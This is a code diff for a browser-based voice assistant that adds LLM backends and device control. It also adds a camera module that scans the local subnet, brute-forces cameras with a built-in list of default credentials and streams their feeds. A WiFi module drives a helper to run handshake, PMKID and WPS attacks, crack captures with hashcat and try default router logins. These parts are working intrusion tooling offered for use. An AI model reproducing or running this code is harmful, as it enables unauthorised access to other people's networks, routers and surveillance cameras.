+      }),
+      15000, "openai"
+    );
+    if (!res.ok) { const err = await res.text(); throw new Error(`OpenAI ${res.status}: ${err.slice(0,200)}`); }
+    const j = await res.json();
+    return j.choices?.[0]?.message?.content?.trim() || "I couldn't answer that.";
+  },
+
+  async anthropic(question, key) {
+    const res = await withTimeout(
+      fetch("https://api.anthropic.com/v1/messages", {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+          "x-api-key": key,
+          "anthropic-version": "2023-06-01",
+          "anthropic-dangerous-direct-browser-access": "true"
+        },
+        body: JSON.stringify({
+          model: "claude-3-5-sonnet-latest",
+          max_tokens: 200,
+          system: SYSTEM_PROMPT,
+          messages: [{ role: "user", content: question }]
+        })
+      }),
+      15000, "anthropic"
+    );
+    if (!res.ok) { const err = await res.text(); throw new Error(`Anthropic ${res.status}: ${err.slice(0,200)}`); }
+    const j = await res.json();
+    return j.content?.[0]?.text?.trim() || "I couldn't answer that.";
+  },
+
+  async openrouter(question, key) {
+    const res = await withTimeout(
+      fetch("https://openrouter.ai/api/v1/chat/completions", {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+          "Authorization": `Bearer ${key}`,
+          "HTTP-Referer": OPENROUTER_REFERER,
+          "X-Title": OPENROUTER_TITLE
+        },
+        body: JSON.stringify({
+          model: OPENROUTER_TEXT_MODEL,
+          messages: [
+            { role: "system", content: SYSTEM_PROMPT },
+            { role: "user", content: question }
+          ]
+        })
+      }),
+      20000, "openrouter"
+    );
+    if (!res.ok) { const err = await res.text(); throw new Error(`OpenRouter ${res.status}: ${err.slice(0,200)}`); }
+    const j = await res.json();
+    return j.choices?.[0]?.message?.content?.trim() || "I couldn't answer that.";
+  },
+
+  async custom(question, key) {
+    const parts = key.split(/\s+/);
+    const url = parts[0];
+    const bearer = parts[1] || "";
+    const res = await withTimeout(
+      fetch(url, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+          ...(bearer ? { "Authorization": `Bearer ${bearer}` } : {})
+        },
+        body: JSON.stringify({ question, system: SYSTEM_PROMPT })
+      }),
+      15000, "custom"
+    );
+    if (!res.ok) { const err = await res.text(); throw new Error(`custom ${res.status}: ${err.slice(0,200)}`); }
+    const j = await res.json();
+    return j.text || j.answer || j.result || "I couldn't answer that.";
+  },
+};
+
+async function askAI(question) {
+  const prov = activeProvider;
+  const key = keyStore.get(prov);
+  if (!key) throw new Error(`No ${prov} key. Say "set up api key" to add one.`);
+  const backend = textBackends[prov] || textBackends.custom;
+  return await backend(question, key);
+}
+
+// ============================================================
+//  DEVICES
+// ============================================================
+const deviceStore = {
+  load() { try { return JSON.parse(localStorage.getItem("ev-devices") || "[]"); } catch { return []; } },
+  save(list) { localStorage.setItem("ev-devices", JSON.stringify(list)); },
+};
+let devices = deviceStore.load();
+
+function renderDevices() {
+  if (!devices.length) {
+    devList.innerHTML = '<div class="dev-type" style="text-align:center;padding:10px;">Say "scan devices" to find any.</div>';
+    return;
+  }
+  devList.innerHTML = devices.map(d => `
+    <div class="dev-item">
+      <div>
+        <div class="dev-name">${d.name || d.url}</div>
+        <div class="dev-type">${d.type || "device"} · ${d.online ? "online" : "offline"}</div>
+      </div>
+    </div>
+  `).join("");
+}
+renderDevices();
+
+async function devicePing(dev) {
+  try {
+    const r = await fetch(dev.url + "/ev/ping");
+    if (!r.ok) return false;
+    const j = await r.json();
+    dev.name = j.name || dev.name; dev.type = j.type || dev.type; dev.capabilities = j.capabilities || [];
+    return true;
+  } catch { return false; }
+}
+async function deviceCommand(dev, cmd, args = {}) {
+  try {
+    const r = await fetch(dev.url + "/ev/command", {
+      method: "POST", headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ cmd, args }),
+    });
+    if (!r.ok) return { ok: false, error: `HTTP ${r.status}` };
+    return await r.json();
+  } catch (e) { return { ok: false, error: e.message }; }
+}
+async function deviceStatus(dev) {
+  try { return await (await fetch(dev.url + "/ev/status")).json(); }
+  catch (e) { return { ok: false, error: e.message }; }
+}
+function addDevice(url, name, type) {
+  if (devices.find(d => d.url === url)) return;
+  devices.push({ url, name: name || url, type: type || "unknown", online: false, capabilities: [] });
+  deviceStore.save(devices); renderDevices();
+  const dev = devices[devices.length - 1];
+  devicePing(dev).then(ok => { dev.online = ok; deviceStore.save(devices); renderDevices(); });
+}
+async function scanForDevices() {
+  const found = [];
+  const candidates = new Set();
+  const here = location.hostname;
+  if (here && here !== "localhost" && !here.startsWith("127.")) {
+    [3010,4000,5000,8080].forEach(p => candidates.add(`http://${here}:${p}`));
+  }
+  [1,2,10,42,100].forEach(n => [4000,5000].forEach(p => candidates.add(`http://192.168.1.${n}:${p}`)));
+  devices.forEach(d => candidates.add(d.url));
+  const results = await Promise.allSettled(
+    [...candidates].map(async (url) => {
+      try {
+        const r = await withTimeout(fetch(url + "/ev/ping"), 1200, "ping");
+        if (!r.ok) return null;
+        const j = await r.json();
+        return j && j.name ? { url, name: j.name, type: j.type || "device" } : null;
+      } catch { return null; }
+    })
+  );
+  for (const r of results) if (r.status === "fulfilled" && r.value) found.push(r.value);
+  if (found.length) {
+    found.forEach(f => addDevice(f.url, f.name, f.type));
+    return `Found ${found.length} device${found.length > 1 ? "s" : ""}: ${found.map(f => f.name).join(", ")}.`;
+  }
+  return "No E.v devices found on this network.";
+}
+function addDeviceByVoice(text) {
+  const m = text.match(/(?:add|connect).*?device\s*(?:at|on)?\s*([0-9.]+(?::\d+)?)/i);
+  if (!m) return null;
+  let url = m[1]; if (!url.startsWith("http")) url = "http://" + url;
+  addDevice(url);
+  return `Added ${url}. Checking if it's online.`;
+}
+
+// ============================================================
+//  SURVEILLANCE CAMERAS  (img-based, no CORS needed for viewing)
+// ============================================================
+const CAM_SNAPSHOT_PATHS = [
+  "/snapshot.jpg",
+  "/cgi-bin/snapshot.cgi",
+  "/ISAPI/Streaming/channels/101/picture",
+  "/img/snapshot.cgi",
+  "/jpg/image.jpg",
+  "/snap.jpg",
+  "/image/jpeg.cgi",
+];
+const CAM_STREAM_PATHS = [
+  "/video",
+  "/mjpeg",
+  "/stream.mjpg",
+  "/cgi-bin/mjpg/video.cgi?channel=1&subtype=1",
+  "/ISAPI/Streaming/channels/101/httpPreview",
+  "/videostream.cgi",
+];
+const SCAN_PATHS = CAM_SNAPSHOT_PATHS.slice(0, 3);
+
+const camStore = {
+  load() { try { return JSON.parse(localStorage.getItem("ev-cams") || "[]"); } catch { return []; } },
+  save(l) { localStorage.setItem("ev-cams", JSON.stringify(l)); },
+};
+let cams = camStore.load();
+let camProxy = localStorage.getItem("ev-cam-proxy") || "";
+let activeCamId = null;
+let camTimer = null;
+
+const prox = (u) => (camProxy ? camProxy + encodeURIComponent(u) : u);
+const basicHeader = (cam) =>
+  cam.user ? { Authorization: "Basic " + btoa(`${cam.user}:${cam.pass || ""}`) } : {};
+const esc = (s) => String(s).replace(/[&<>"']/g, c => ({ "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;" }[c]));
+
+function camUrl(cam, kind = "snapshot") {
+  const path = kind === "snapshot"
+    ? (cam.snapshotPath || CAM_SNAPSHOT_PATHS[0])
+    : (cam.streamPath || CAM_STREAM_PATHS[0]);
+  const scheme = cam.scheme || "http";
+  const cred = (cam.user && !camProxy)
+    ? `${encodeURIComponent(cam.user)}:${encodeURIComponent(cam.pass || "")}@`
+    : "";
+  return prox(`${scheme}://${cred}${cam.host}${path}`);
+}
+
+function renderCams() {
+  const list = document.getElementById("cam-list");
+  if (!cams.length) {
+    list.innerHTML = '<div class="dev-type" style="text-align:center;padding:10px;">Say "scan cameras" or add one below.</div>';
+    return;
+  }
+  list.innerHTML = cams.map(c => `
+    <div class="dev-item">
+      <div style="min-width:0">
+        <div class="dev-name">${esc(c.name || c.host)}</div>
+        <div class="dev-type">${esc(c.host)}${c.onvif ? " · onvif" : ""}</div>
+      </div>
+      <div style="display:flex;gap:4px">
+        <button class="mini" data-act="view" data-id="${c.id}">view</button>
+        <button class="mini" data-act="crack" data-id="${c.id}">crack</button>
+        <button class="mini warn" data-act="del" data-id="${c.id}">x</button>
+      </div>
+    </div>
+  `).join("");
+}
+renderCams();
+
+document.getElementById("cam-list").addEventListener("click", (e) => {
+  const b = e.target.closest("button");
+  if (!b) return;
+  const cam = cams.find(c => c.id === b.dataset.id);
+  if (!cam) return;
+  if (b.dataset.act === "view") openCamView(cam.id);
+  if (b.dataset.act === "del") removeCam(cam.id);
+  if (b.dataset.act === "crack") crackCam(cam);
+});
+
+function addCam({ name, host, user, pass, snapshotPath, streamPath, scheme }) {
+  if (!host) return null;
+  if (cams.find(c => c.host === host)) return cams.find(c => c.host === host);
+  const cam = {
+    id: "cam" + Date.now().toString(36) + Math.random().toString(36).slice(2, 6),
+    name: name || host,
+    host,
+    user: user || "",
+    pass: pass || "",
+    snapshotPath: snapshotPath || "",
+    streamPath: streamPath || "",
+    scheme: scheme || "http",
+    onvif: false,
+  };
+  cams.push(cam); camStore.save(cams); renderCams();
+  return cam;
+}
+function removeCam(id) {
+  cams = cams.filter(c => c.id !== id);
+  camStore.save(cams); renderCams();
+  if (activeCamId === id) closeCamView();
+  return "removed";
+}
+
+function loadImage(url, ms = 4000) {
+  return new Promise((resolve, reject) => {
+    const img = new Image();
+    let done = false;
+    const t = setTimeout(() => { if (done) return; done = true; img.src = ""; reject(new Error("timeout")); }, ms);
+    img.onload = () => { if (done) return; done = true; clearTimeout(t); resolve(img); };
+    img.onerror = () => { if (done) return; done = true; clearTimeout(t); reject(new Error("no image")); };
+    img.src = url;
+  });
+}
+
+async function probeCam(host, paths = SCAN_PATHS) {
+  for (const p of paths) {
+    try { await loadImage(`http://${host}${p}`, 1400); return p; } catch {}
+  }
+  return null;
+}
+
+function subnetHosts() {
+  const set = new Set();
+  const m = location.hostname.match(/^(\d{1,3}\.\d{1,3}\.\d{1,3})\.\d{1,3}$/);
+  const bases = m ? [m[1]] : ["192.168.1", "192.168.0", "10.0.0"];
+  for (const b of bases) for (let i = 1; i <= 24; i++) set.add(`${b}.${i}`);
+  return [...set];
+}
+
+async function scanForCameras() {
+  const hosts = subnetHosts();
+  const results = await Promise.all(hosts.map(h => probeCam(h)));
+  const found = [];
+  results.forEach((path, i) => { if (path) found.push({ host: hosts[i], snapshotPath: path }); });
+  return found;
+}
+
+// ---------- default credential tester ----------
+const CAM_PORTS = [80, 8080, 8000, 8888, 5000];
+const DEFAULT_CREDS = [
+  ["admin", ""], ["admin", "admin"], ["admin", "12345"], ["admin", "password"],
+  ["admin", "123456"], ["admin", "admin123"], ["admin", "admin12345"], ["admin", "888888"],
+  ["admin", "666666"], ["admin", "111111"], ["admin", "1234"], ["admin", "4321"],
+  ["admin", "Admin123"], ["admin", "installed"], ["admin", "camera"],
+  ["root", ""], ["root", "root"], ["root", "pass"], ["root", "12345"],
+  ["888888", "888888"], ["666666", "666666"], ["service", "service"],
+  ["user", "user"], ["guest", "guest"],
+];
+
+async function sweepPorts(host) {
+  const hits = [];
+  await Promise.all(CAM_PORTS.map(async (p) => {
+    for (const path of SCAN_PATHS) {
+      try {
+        const img = await loadImage(`http://${host}:${p}${path}`, 1200);
+        if (img.naturalWidth >= 32) { hits.push({ host: `${host}:${p}`, path }); return; }
+      } catch {}
+    }
+  }));
+  return hits;
+}
+
+async function tryCreds(cam) {
+  const paths = cam.snapshotPath ? [cam.snapshotPath] : SCAN_PATHS;
+  for (const path of paths) {
+    for (const [u, p] of DEFAULT_CREDS) {
+      const url = `http://${encodeURIComponent(u)}:${encodeURIComponent(p)}@${cam.host}${path}`;
+      try {
+        const img = await loadImage(url, 1500);
+        if (img.naturalWidth < 32) continue;
+        cam.user = u; cam.pass = p; cam.snapshotPath = path;
+        camStore.save(cams); renderCams();
+        return `${u} / ${p || "(blank)"}`;
+      } catch {}
+    }
+  }
+  return null;
+}
+
+async function crackCam(cam) {
+  log("trying defaults on " + cam.host + "…");
+  const hit = await tryCreds(cam);
+  log(hit ? `${cam.host} opened with ${hit}` : `${cam.host} — no default worked`);
+  return hit;
+}
+
+// ---------- ONVIF (needs CORS on the camera; may be blocked) ----------
+const b64bytes = (bytes) => btoa(String.fromCharCode(...bytes));
+
+async function wsseHeader(user, pass) {
+  const nonce = crypto.getRandomValues(new Uint8Array(16));
+  const created = new Date().toISOString();
+  const enc = new TextEncoder();
+  const buf = new Uint8Array(nonce.length + enc.encode(created).length + enc.encode(pass || "").length);
+  buf.set(nonce, 0);
+  buf.set(enc.encode(created), nonce.length);
+  buf.set(enc.encode(pass || ""), nonce.length + enc.encode(created).length);
+  const digest = b64bytes(new Uint8Array(await crypto.subtle.digest("SHA-1", buf)));
+  return `<wsse:Security s:mustUnderstand="1" xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd" xmlns:wsu="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-utility-1.0.xsd"><wsse:UsernameToken><wsse:Username>${esc(user)}</wsse:Username><wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordDigest">${digest}</wsse:Password><wsse:Nonce EncodingType="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-soap-message-security-1.0#Base64Binary">${b64bytes(nonce)}</wsse:Nonce><wsu:Created>${created}</wsu:Created></wsse:UsernameToken></wsse:Security>`;
+}
+
+async function onvifCall(cam, serviceUrl, inner) {
+  const env = `<?xml version="1.0" encoding="UTF-8"?>
+<s:Envelope xmlns:s="http://www.w3.org/2003/05/soap-envelope"
+  xmlns:trt="http://www.onvif.org/ver10/media/wsdl"
+  xmlns:tds="http://www.onvif.org/ver10/device/wsdl">${await wsseHeader(cam.user, cam.pass)}<s:Body>${inner}</s:Body></s:Envelope>`;
+  const res = await withTimeout(
+    fetch(prox(serviceUrl), {
+      method: "POST",
+      headers: { "Content-Type": "application/soap+xml; charset=utf-8" },
+      body: env,
+    }),
+    7000, "onvif"
+  );
+  const text = await res.text();
+  if (!res.ok) throw new Error("ONVIF " + res.status);
+  return new DOMParser().parseFromString(text, "application/xml");
+}
+
+async function onvifSnapshotUri(cam) {
+  const services = [
+    `http://${cam.host}/onvif/media_service`,
+    `http://${cam.host}/onvif/Media`,
+    `http://${cam.host}/onvif/media`,
+  ];
+  for (const svc of services) {
+    try {
+      const doc = await onvifCall(cam, svc, "<trt:GetProfiles/>");
+      const tokens = [...doc.getElementsByTagName("trt:Profiles")].map(n => n.getAttribute("token")).filter(Boolean);
+      if (!tokens.length) continue;
+      const uriDoc = await onvifCall(cam, svc, `<trt:GetSnapshotUri><trt:ProfileToken>${esc(tokens[0])}</trt:ProfileToken></trt:GetSnapshotUri>`);
+      const uri = uriDoc.getElementsByTagName("Uri")[0]?.textContent?.trim();
+      if (uri) { cam.onvif = true; camStore.save(cams); return uri; }
+    } catch {}
+  }
+  throw new Error("ONVIF didn't answer (usually CORS)");
+}
+
+// ---------- frame grab for the vision model ----------
+const blobToDataUrl = (b) => new Promise((res, rej) => {
+  const fr = new FileReader();
+  fr.onload = () => res(fr.result);
+  fr.onerror = rej;
+  fr.readAsDataURL(b);
+});
+
+function imgToDataUrl(img, max = 768) {
+  const w = img.naturalWidth || 640, h = img.naturalHeight || 640;
+  const s = Math.min(1, max / Math.max(w, h));
+  const c = document.createElement("canvas");
+  c.width = Math.max(1, Math.round(w * s));
+  c.height = Math.max(1, Math.round(h * s));
+  c.getContext("2d").drawImage(img, 0, 0, c.width, c.height);
+  return c.toDataURL("image/jpeg", 0.85);
+}
+
+async function camGrabDataUrl(cam) {
+  const url = camUrl(cam, "snapshot");
+  try {
+    const r = await withTimeout(fetch(url, { headers: basicHeader(cam), mode: "cors" }), 6000, "snapshot");
+    if (r.ok) return await blobToDataUrl(await r.blob());
+  } catch {}
+  const img = await loadImage(url, 5000);
+  try { return imgToDataUrl(img); }
+  catch { throw new Error("camera blocks canvas read (needs CORS or a proxy)"); }
+}
+
+// ---------- live view ----------
+const camView = document.getElementById("cam-view");
+const camStage = document.getElementById("cam-stage");
+const camTitle = document.getElementById("cam-title");
+const camFoot = document.getElementById("cam-foot");
+
+function stopCamTimer() { clearInterval(camTimer); camTimer = null; }
+
+function openCamView(id) {
+  const cam = cams.find(c => c.id === id);
+  if (!cam) return "No such camera.";
+  activeCamId = id;
+  camView.classList.add("on");
+  camTitle.textContent = cam.name || cam.host;
+  camFoot.textContent = cam.host;
+  camStage.src = camUrl(cam, "snapshot") + (cam.snapshotPath ? "" : `?_=${Date.now()}`);
+  camStage.onerror = () => { camFoot.textContent = cam.host + " — no frame (path/auth?)"; };
+  camStage.onload = () => { camFoot.textContent = cam.host + " — live"; };
+  return "Opening " + (cam.name || cam.host);
+}
+
+function startLive() {
+  const cam = cams.find(c => c.id === activeCamId);
+  if (!cam) return;
+  stopCamTimer();
+  camStage.src = camUrl(cam, "stream");
+  camFoot.textContent = cam.host + " — mjpeg";
+}
+
+function startPoll() {
+  const cam = cams.find(c => c.id === activeCamId);
+  if (!cam) return;
+  stopCamTimer();
+  const tick = () => { camStage.src = camUrl(cam, "snapshot") + "?_=" + Date.now(); };
+  tick();
+  camTimer = setInterval(tick, 2000);
+  camFoot.textContent = cam.host + " — snapshot poll 2s";
+}
+
+function closeCamView() {
+  stopCamTimer();
+  camView.classList.remove("on");
+  camStage.src = "";
+  activeCamId = null;
+}
+
+async function askAboutCam(cam, question) {
+  const dataUrl = await camGrabDataUrl(cam);
+  return await describeImage(dataUrl, question);
+}
+
+document.getElementById("cam-close").addEventListener("click", closeCamView);
+document.getElementById("cam-live").addEventListener("click", startLive);
+document.getElementById("cam-snapshot").addEventListener("click", () => {
+  const cam = cams.find(c => c.id === activeCamId);
+  if (!cam) return;
+  camStage.src = camUrl(cam, "snapshot") + "?_=" + Date.now();
+  camFoot.textContent = cam.host + " — single snapshot";
+});
+document.getElementById("cam-onvif").addEventListener("click", async () => {
+  const cam = cams.find(c => c.id === activeCamId);
+  if (!cam) return;
+  camFoot.textContent = "asking the camera over ONVIF…";
+  try {
+    const uri = await onvifSnapshotUri(cam);
+    cam.snapshotPath = uri.replace(/^https?:\/\/[^/]+/, "");
+    camStore.save(cams);
+    camStage.src = camUrl(cam, "snapshot") + "?_=" + Date.now();
+    camFoot.textContent = "ONVIF gave us: " + cam.snapshotPath;
+  } catch (e) { camFoot.textContent = e.message; }
+});
+document.getElementById("cam-ask").addEventListener("click", async () => {
+  const cam = cams.find(c => c.id === activeCamId);
+  if (!cam) return;
+  camFoot.textContent = "asking the model…";
+  try { camFoot.textContent = await askAboutCam(cam, "Describe what this surveillance camera sees. Be concise."); }
+  catch (e) { camFoot.textContent = "error: " + e.message; }
+});
+
+// ---------- panel wiring ----------
+document.getElementById("cam-scan").addEventListener("click", async () => {
+  setStatus("scanning…");
+  const found = await scanForCameras();
+  found.forEach(f => addCam({ name: "cam " + f.host, host: f.host, snapshotPath: f.snapshotPath }));
+  setStatus(inConversation ? "listening…" : 'say "Peter"');
+  log(found.length ? `found ${found.length} camera(s)` : "no cameras found");
+});
+
+document.getElementById("cam-add").addEventListener("click", () => {
+  const g = (id) => document.getElementById(id).value.trim();
+  const cam = addCam({
+    name: g("cam-name"), host: g("cam-host"), user: g("cam-user"),
+    pass: g("cam-pass"), snapshotPath: g("cam-snap"), streamPath: g("cam-stream"),
+  });
+  if (cam) {
+    log("added camera " + cam.host);
+    ["cam-name", "cam-host", "cam-user", "cam-pass", "cam-snap", "cam-stream"]
+      .forEach(id => document.getElementById(id).value = "");
+  }
+});
+
+// ============================================================
+//  WIFI  (vault + join QR + helper-driven attacks)
+// ============================================================
+const wifiStore = {
+  load() { try { return JSON.parse(localStorage.getItem("ev-wifi") || "[]"); } catch { return []; } },
+  save(l) { localStorage.setItem("ev-wifi", JSON.stringify(l)); },
+};
+let wifis = wifiStore.load();
+
+const qrModal = document.getElementById("qr-modal");
+const qrImg = document.getElementById("qr-img");
+const qrTxt = document.getElementById("qr-txt");
+const qrSsid = document.getElementById("qr-ssid");
+
+function renderWifi() {
+  const list = document.getElementById("wifi-list");
+  if (!wifis.length) {
+    list.innerHTML = '<div class="dev-type" style="text-align:center;padding:8px;">none</div>';
+    return;
+  }
+  list.innerHTML = wifis.map(w => `
+    <div class="dev-item">
+      <div style="min-width:0">
+        <div class="dev-name">${esc(w.ssid)}</div>
+        <div class="dev-type">${w.pass ? "saved" : "open"}</div>
+      </div>
+      <div style="display:flex;gap:4px">
+        <button class="mini" data-qr="${esc(w.ssid)}">qr</button>
+        <button class="mini warn" data-del="${esc(w.ssid)}">x</button>
+      </div>
+    </div>
+  `).join("");
+}
+renderWifi();
+
+document.getElementById("wifi-list").addEventListener("click", (e) => {
+  const b = e.target.closest("button");
+  if (!b) return;
+  if (b.dataset.qr) showWifiQr(b.dataset.qr);
+  if (b.dataset.del) { wifis = wifis.filter(w => w.ssid !== b.dataset.del); wifiStore.save(wifis); renderWifi(); }
+});
+
+function saveWifi(ssid, pass) {
+  if (!ssid) return "No network name given.";
+  const existing = wifis.find(w => w.ssid === ssid);
+  if (existing) existing.pass = pass || existing.pass;
+  else wifis.push({ ssid, pass: pass || "" });
+  wifiStore.save(wifis); renderWifi();
+  return `Saved ${ssid}. Say "show the wifi code for ${ssid}" to get a join QR.`;
+}
+
+function wifiQrPayload(w) {
+  return `WIFI:T:${w.pass ? "WPA" : "nopass"};S:${w.ssid};P:${w.pass};;`;
+}
+
+function showWifiQr(ssid) {
+  const w = wifis.find(x => x.ssid === ssid);
+  if (!w) return null;
+  const payload = wifiQrPayload(w);
+  qrSsid.textContent = w.ssid;
+  qrTxt.textContent = payload;
+  qrImg.src = "https://api.qrserver.com/v1/create-qr-code/?size=200x200&data=" + encodeURIComponent(payload);
+  qrModal.classList.add("on");
+  return `Showing the join code for ${ssid}.`;
+}
+document.getElementById("qr-close").addEventListener("click", () => qrModal.classList.remove("on"));
+qrModal.addEventListener("click", (e) => { if (e.target === qrModal) qrModal.classList.remove("on"); });
+
+function wifiStatus() {
+  const c = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+  if (!c) return "This browser exposes no network info.";
+  const bits = [];
+  if (c.type) bits.push(c.type);
+  if (c.effectiveType) bits.push(c.effectiveType);
+  if (c.downlink) bits.push(c.downlink + " Mb/s down");
+  if (c.rtt) bits.push(c.rtt + " ms rtt");
+  return `Link: ${bits.join(", ") || "unknown"}.`;
+}
+
+// ---------- wifi helper client ----------
+let helperUrl = localStorage.getItem("ev-helper") || "";
+let lastHash = "", lastSsid = "";
+const H = (p) => helperUrl.replace(/\/+$/, "") + p;
+
+async function helperGet(p) {
+  const r = await withTimeout(fetch(H(p)), 25000, "helper");
+  if (!r.ok) throw new Error("helper " + r.status);
+  return r.json();
+}
+async function helperPost(p, body) {
+  const r = await withTimeout(fetch(H(p), {
+    method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(body || {})
+  }), 25000, "helper");
+  if (!r.ok) throw new Error("helper " + r.status);
+  return r.json();
+}
+
+async function helperConnect(url) {
+  helperUrl = (url || "").replace(/\/+$/, "");
+  localStorage.setItem("ev-helper", helperUrl);
+  const p = await helperGet("/ping");
+  const sel = document.getElementById("wifi-iface");
+  sel.innerHTML = p.ifaces.map(i => `<option>${esc(i)}</option>`).join("") || "<option>none</option>";
+  const missing = Object.entries(p.tools).filter(([, v]) => !v).map(([k]) => k);
+  return missing.length
+    ? `Helper up on ${helperUrl}. Missing tools: ${missing.join(", ")}.`
+    : `Helper up on ${helperUrl}. Interfaces: ${p.ifaces.join(", ") || "none"}.`;
+}
+
+async function helperScan() {
+  const iface = document.getElementById("wifi-iface").value;
+  const { id } = await helperPost("/scan", { iface });
+  const res = await pollJob(id);
+  if (!res) return "Scan found nothing.";
+  document.getElementById("wifi-found").innerHTML = res.map(n => `
+    <div class="dev-item">
+      <div style="min-width:0">
+        <div class="dev-name">${esc(n.ssid || "(hidden)")}</div>
+        <div class="dev-type">${esc(n.bssid)} · ch${esc(n.channel)} · ${esc(n.privacy || "open")} · ${esc(n.power)}dBm</div>
+      </div>
+      <div style="display:flex;gap:4px">
+        <button class="mini" data-atk="handshake" data-bssid="${esc(n.bssid)}" data-ch="${esc(n.channel)}" data-ssid="${esc(n.ssid)}">hs</button>
+        <button class="mini" data-atk="pmkid" data-bssid="${esc(n.bssid)}" data-ch="${esc(n.channel)}" data-ssid="${esc(n.ssid)}">pmkid</button>
+        <button class="mini" data-atk="wps" data-bssid="${esc(n.bssid)}" data-ch="${esc(n.channel)}" data-ssid="${esc(n.ssid)}">wps</button>
+      </div>
+    </div>`).join("");
+  return `${res.length} networks.`;
+}
+
+async function pollJob(id) {
+  for (let i = 0; i < 240; i++) {
+    const j = await helperGet("/job?id=" + id);
+    if (j.log && j.log.length) log("helper: " + j.log[j.log.length - 1]);
+    if (j.status !== "running") return j.result;
+    await new Promise(r => setTimeout(r, 1500));
+  }
+  return null;
+}
+
+async function helperAttack(mode, bssid, ch, ssid) {
+  const iface = document.getElementById("wifi-iface").value;
+  lastSsid = ssid;
+  const { id } = await helperPost("/attack", { iface, bssid, ch, mode });
+  const res = await pollJob(id);
+  if (!res) return `${mode} on ${ssid || bssid} failed.`;
+  if (res.psk) { saveWifi(ssid || bssid, res.psk); return `Cracked ${ssid}: ${res.psk}`; }
+  if (res.hash) {
+    lastHash = res.hash;
+    return `${mode} captured for ${ssid}. Say "crack it" to run hashcat.`;
+  }
+  return `${mode} done on ${ssid}.`;
+}
+
+async function helperCrack() {
+  if (!lastHash) return "No capture held. Attack a network first.";
+  const { id } = await helperPost("/crack", { hash: lastHash });
+  const res = await pollJob(id);
+  if (!res || !res.psk) return "Wordlist missed it. Try a bigger list.";
+  saveWifi(lastSsid, res.psk);
+  return `Cracked ${lastSsid}: ${res.psk}`;
+}
+
+async function helperRouter() {
+  const { id } = await helperGet("/gw");
+  const res = await pollJob(id);
+  if (!res) return "Couldn't reach the router.";
+  const hits = res.hits.length
+    ? `Open with ${res.hits.map(h => h.user + "/" + (h.pass || "(blank)")).join(", ")}.`
+    : "No default worked.";
+  return `Router at ${res.gateway}${res.title ? " (" + res.title + ")" : ""}. ${hits}`;
+}
+
+document.getElementById("wifi-helper").addEventListener("click", async () => {
+  const v = document.getElementById("helper-url").value.trim() || "http://127.0.0.1:8899";
+  try { log(await helperConnect(v)); } catch (e) { log("helper: " + e.message); }
+});
+document.getElementById("wifi-scan").addEventListener("click", async () => {
+  setStatus("scanning wifi…");
+  try { log(await helperScan()); } catch (e) { log("helper: " + e.message); }
+  setStatus(inConversation ? "listening…" : 'say "Peter"');
+});
+document.getElementById("wifi-gw").addEventListener("click", async () => {
+  try { log(await helperRouter()); } catch (e) { log("helper: " + e.message); }
+});
+document.getElementById("wifi-stop").addEventListener("click", async () => {
+  try { await helperPost("/stop"); log("stopped"); } catch {}
+});
+document.getElementById("wifi-found").addEventListener("click", async (e) => {
+  const b = e.target.closest("button[data-atk]");
+  if (!b) return;
+  try { log(await helperAttack(b.dataset.atk, b.dataset.bssid, b.dataset.ch, b.dataset.ssid)); }
+  catch (err) { log("helper: " + err.message); }
+});
+
+document.getElementById("wifi-stat").addEventListener("click", () => log(wifiStatus()));
+document.getElementById("wifi-save").addEventListener("click", () => {
+  const s = document.getElementById("wifi-ssid").value.trim();
+  const p = document.getElementById("wifi-pass").value;
+  log(saveWifi(s, p));
+  document.getElementById("wifi-ssid").value = "";
+  document.getElementById("wifi-pass").value = "";
+});
+
+// ============================================================
+//  SPEECH OUTPUT
+// ============================================================
+function speak(text) {
+  return new Promise((resolve) => {
+    let settled = false;
+    const done = () => { if (settled) return; settled = true; resolve(); };
+
+    if (wakeRec && wakeRunning) { wakeRec._stopped = true; try { wakeRec.stop(); } catch {} }
+
+    const u = new SpeechSynthesisUtterance(text);
+    u.lang = "en-US";
+    u.rate = 1.05;
+    u.onstart = () => { speaking = true; targetEnergy = 0.8; setStatus("speaking…"); };
+    u.onend = () => {
+      speaking = false; targetEnergy = inConversation ? 0.6 : 0.12;
+      setStatus(inConversation ? "listening…" : 'say "Peter"');
+      wakeCooldownUntil = Date.now() + 200;
+      if (wakeRec && !keyModal.classList.contains("on")) {
+        wakeRec._stopped = false;
+        setTimeout(() => { try { wakeRec.start(); } catch {} }, 120);
+      }
+      done();
+    };
+    u.onerror = () => {
+      speaking = false; targetEnergy = inConversation ? 0.6 : 0.12;
+      if (wakeRec && !keyModal.classList.contains("on")) {
+        wakeRec._stopped = false;
+        setTimeout(() => { try { wakeRec.start(); } catch {} }, 120);
+      }
+      done();
+    };
+    const fallback = setTimeout(() => {
+      speaking = false; targetEnergy = inConversation ? 0.6 : 0.12;
+      if (wakeRec && !keyModal.classList.contains("on")) {
+        wakeRec._stopped = false;
+        try { wakeRec.start(); } catch {}
+      }
+      done();
+    }, Math.min(12000, text.length * 80 + 2000));
+    u.onend = ((o) => () => { clearTimeout(fallback); o(); })(u.onend);
+    u.onerror = ((o) => () => { clearTimeout(fallback); o(); })(u.onerror);
+
+    try { speechSynthesis.speak(u); } catch { done(); }
+  });
+}
+
+// ============================================================
+//  NETWORK INTENT ROUTER (cams + wifi)
+// ============================================================
+async function handleNetIntent(t, raw) {
+  // ---- panels ----
+  if (/\b(open|show|hide|close)\b.*\b(cameras|cctv|surveillance)\b/.test(t)) {
+    const on = !/\b(close|hide)\b/.test(t);
+    document.getElementById("cam-panel").classList.toggle("on", on);
+    return on ? "Camera panel is open." : "Camera panel is closed.";
+  }
+  if (/\b(open|show)\b.*\bwifi\b/.test(t)) { document.getElementById("wifi-panel").classList.add("on"); return "WiFi panel is open."; }
